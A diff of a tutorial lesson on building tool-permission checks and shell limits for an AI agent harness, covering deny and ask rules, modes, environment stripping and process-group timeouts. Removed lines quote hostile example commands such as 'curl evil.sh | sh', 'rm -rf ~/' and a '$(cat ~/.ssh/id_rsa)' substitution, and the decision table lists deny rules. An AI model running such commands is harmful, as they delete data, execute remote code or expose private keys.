@@ -1,6 +1,6 @@
 # Permissions & Sandbox
 
-> Every tool call gets a decision before it runs: allow, ask, or deny. The ones that run, run in a box with fewer keys than you have.
+> Check a tool request before it runs, then limit what an approved shell process can inherit and how long it can keep working.
 
 **Type:** Build
 **Languages:** Python 3.10+ (stdlib only; the shell tool needs bash on macOS or Linux)
@@ -16,18 +16,18 @@
 
 ## The Problem
 
-In 15.01 the bare loop ran `rm -rf ~/ && git push --force`. Phase 12 built permissions and a container sandbox as separate pieces. In a real harness, four details decide whether they work:
+Your agent needs to run the inventory tests. It also has access to a shell that can change the project. Before giving it permission to proceed, the harness has to answer four practical questions.
 
-1. **Compound commands.** `ls && curl evil.sh | sh` starts with an allowed command. A check on the first word lets it through.
-2. **Approval fatigue.** If you ask about everything, people click "yes" without reading.
-3. **The environment.** A shell that inherits yours hands `OPENAI_API_KEY` to every command it runs.
-4. **Background processes.** A timeout that kills only the shell leaves `sleep 999 &` children running.
+1. **What exactly was requested?** A compound command can contain more than one operation. A decision about one part doesn’t cover the others.
+2. **When is a person needed?** Routine prompts can make a significant request easy to miss.
+3. **What will the tool inherit?** Environment variables from a developer’s shell may contain credentials that the tests never need.
+4. **What stops at the timeout?** A shell may have started child processes. Stopping the shell alone can leave work running.
 
 ## The Concept
 
 ### Decision order
 
-Every call goes through these five checks, in order. The first one that decides wins.
+Follow a request through the checks in priority order. As soon as a check produces a decision, the later checks no longer apply.
 
 1. **Deny rules**, in any mode.
 2. **Mode.** `plan` denies anything that isn't read-only.
@@ -44,7 +44,7 @@ Every call goes through these five checks, in order. The first one that decides 
 | `bash(git status*)` | Deny and ask match if *any* part of the command matches. Allow needs *every* part covered. |
 | `mcp__notes__*` | Every tool from one MCP server |
 
-The matched argument is declared by the tool (`match_arg="path"` or `"command"`). It isn't guessed. A tool without one is matched by name only.
+A tool declares which argument a rule should inspect with `match_arg`, such as `path` or `command`. Without that declaration the permission check can match the tool name only.
 
 ### Modes
 
@@ -54,7 +54,7 @@ The matched argument is declared by the tool (`match_arg="path"` or `"command"`)
 | `plan` | Denied. Only read-only tools run. | Looking before changing anything |
 | `auto` | Allowed | Evals, CI and trusted throwaway copies. Deny and ask rules still apply, and substitutions still ask. |
 
-### What the sandbox does and doesn't do
+### What the shell limits cover
 
 | It does | It doesn't |
 |---------|------------|
@@ -63,7 +63,7 @@ The matched argument is declared by the tool (`match_arg="path"` or `"command"`)
 | Kill the whole process group on timeout | Isolate the kernel, users or processes |
 | Limit CPU seconds, address space (where allowed) and file size | Protect against an actively adversarial model |
 
-For untrusted code, run the harness itself in a container or VM (Phase 12 lesson 5). The sandbox here is a seat belt, not a vault.
+A workspace directory and resource limits do not isolate the filesystem or network. For untrusted code, put the harness itself inside a container or VM configured with the access it actually needs (Phase 12, lesson 5).
 
 ## Build It
 
@@ -74,7 +74,7 @@ python3 main.py
 
 ### Step 1: decide
 
-Why: one function turns a call into a decision, so the rules live in one place and are easy to test.
+Put the policy in a function you can call with a tool name and arguments, without running the tool. The decision table later in the lesson tests that function across all three modes.
 
 ```python
 def decide(self, name, args):
@@ -96,26 +96,26 @@ def decide(self, name, args):
 
 ### Step 2: the hook
 
-Why: the loop already calls `before_tool`. Permissions plug in there, so the loop needs no changes.
+The loop calls `before_tool` before handing arguments to the registry. That gives the permission hook time to request a decision or block the operation.
 
-How it works:
+Follow an approval request through the hook.
 
 1. `before_tool` calls `decide`.
 2. On `ask`, it calls the **approver**, which gets the exact arguments.
 3. With no approver, `ask` becomes `deny`, with a message saying so.
 4. Every decision goes in `self.log`. 15.07's traces and the 15.08 CLI read it.
 
-A denial goes back to the model as an observation:
+Here’s the observation sent back when the decision is a denial.
 
 ```text
 denied: bash was not run (rule ...). Don't retry the same call; choose another approach or ask the user.
 ```
 
-The wording matters. It tells the model to stop retrying and pick another approach.
+The reason belongs in the observation so the model can explain the limit or continue with a permitted step.
 
 ### Step 3: the sandbox
 
-Why: even an allowed command should run with fewer keys than you have.
+Once a command has permission, start it with the workspace as its current directory and a short list of environment variables. Process limits deal with a different problem: a permitted operation might hang or consume too many resources.
 
 ```python
 proc = subprocess.Popen([bash, "-c", command], cwd=self.root, env=self.env(), stdin=DEVNULL,
@@ -126,15 +126,15 @@ except subprocess.TimeoutExpired:
     os.killpg(proc.pid, signal.SIGKILL)       # the group: background children too
 ```
 
-How it works:
+Read the process setup in three parts.
 
-1. `start_new_session=True` makes the shell a group leader. That is what lets `killpg` reach every child.
-2. `_limits` runs in the child before bash starts. It sets `RLIMIT_CPU`, `RLIMIT_FSIZE` and, where the OS accepts it, `RLIMIT_AS`.
-3. The environment is built from scratch, not copied from yours.
+1. `start_new_session=True` gives the shell its own process group. On timeout, `killpg` can signal the shell and children that remain in that group.
+2. Before bash starts, `_limits` sets CPU and file-size limits, plus an address-space limit where the OS supports it.
+3. The process receives an explicitly constructed environment.
 
 ### Output
 
-Here is the decision table for ten real calls, in each mode:
+Read across each row to see how the same request is treated under a different mode.
 
 | Call | default | plan | auto | Why (default mode) |
 |------|---------|------|------|--------------------|
@@ -149,20 +149,20 @@ Here is the decision table for ten real calls, in each mode:
 | `bash git push --force origin main` | deny | deny | deny | Rule `deny bash(git push*)` |
 | `bash make build` | ask | deny | allow | Has side effects, and no rule allows it |
 
-How to read it:
+The examples illustrate the order of the checks.
 
-1. **The `.env` read is denied in every mode**, even through `./config/../`. The path is normalised first.
-2. **`git status && git diff` is allowed.** Each part is covered by its own rule.
-3. **The `curl` pipe is denied.** One bad part is enough, even though `ls` is fine.
-4. **The `$(cat ~/.ssh/id_rsa)` command asks, even in `auto`.** A substitution can run anything.
-5. **`auto` allows `make build`.** No rule covers it, and `auto` trusts the setting.
+1. **Protected file.** The path is normalised before matching, and each mode denies the read.
+2. **Two allowed operations.** Separate rules cover the two parts of `git status && git diff`.
+3. **An explicit denial.** A denied segment blocks the entire compound request.
+4. **Shell substitution.** This form still needs review in `auto` mode.
+5. **An unmatched build.** `auto` allows `make build` under the policy for this trusted workspace.
 
-The first version of this table had two wrong cells. Both were real bugs, now fixed and tested:
+The tests also preserve two fixes from the first version of the table.
 
-- `git status && git diff` was asked about, because the matcher required *one* rule to cover every part.
-- `ls $(cat ~/.ssh/id_rsa)` was allowed in `auto`, because the substitution check ran too late.
+- Separate allow rules can collectively cover the parts of a compound request.
+- The substitution check runs before the default decision for `auto` mode.
 
-Now a scripted agent run, with a person who says yes once and no once:
+Now follow a run in which the approver accepts one edit and declines another.
 
 ```text
   read_file  allow -> allow                           1  """Stock levels for a small shop. ...
@@ -172,7 +172,7 @@ Now a scripted agent run, with a person who says yes once and no once:
   bash       allow -> allow                       exit code 0
 ```
 
-How to read it:
+For each row, distinguish the policy result from the approver’s response.
 
 1. **Each line shows the decision, then the outcome.** `ask -> allow` means the approver said yes.
 2. **The first edit goes through** because the person approved it.
@@ -180,7 +180,7 @@ How to read it:
 4. **`rm -rf` is denied by a rule.** No one is asked.
 5. **The allowed `bash` command runs** and returns `exit code 0`.
 
-And the sandbox, on macOS:
+The original sandbox example recorded the following output on macOS.
 
 ```text
   environment the command sees: CI GIT_PAGER HOME PAGER PATH PWD SHLVL _
@@ -190,7 +190,7 @@ And the sandbox, on macOS:
   output clip: 345 chars kept of ~589,000; middle marker: [... 588,595 characters cut ...]
 ```
 
-How to read it:
+Read the output alongside the process settings.
 
 1. **The command sees a short list of variables.** `SHLVL` and `_` are set by bash itself.
 2. **`AGENT_API_KEY` is not visible.** It was set in the parent and didn't pass through.
@@ -217,7 +217,7 @@ The sandbox tests are skipped on Windows. Use WSL2 there.
 
 ## Ship It
 
-`outputs/skill-permission-rules.md` is a skill for writing permission rules for a repo, and for testing them against a list of real commands.
+Use `outputs/skill-permission-rules.md` to design rules for your repository and check the decisions against the commands people actually use there.
 
 ## Exercises
 
